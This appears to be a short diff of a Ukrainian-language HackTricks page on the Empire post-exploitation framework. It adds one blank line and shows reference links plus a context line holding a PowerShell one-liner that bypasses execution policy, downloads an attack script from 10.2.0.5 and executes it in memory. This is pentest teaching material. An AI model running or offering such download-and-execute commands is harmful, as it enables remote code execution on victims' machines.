@@ -585,4 +585,5 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 - [26] [Вікі Empire](https://bc-security.gitbook.io/empire-wiki/)
 - [27] [multi_generate_agent | Вікі Empire](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
 - [28] [Unit 42 — кампанія Blinder Tunnel націлена на критичну інфраструктуру Іраку](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+
 {{#include ../../banners/hacktricks-training.md}}
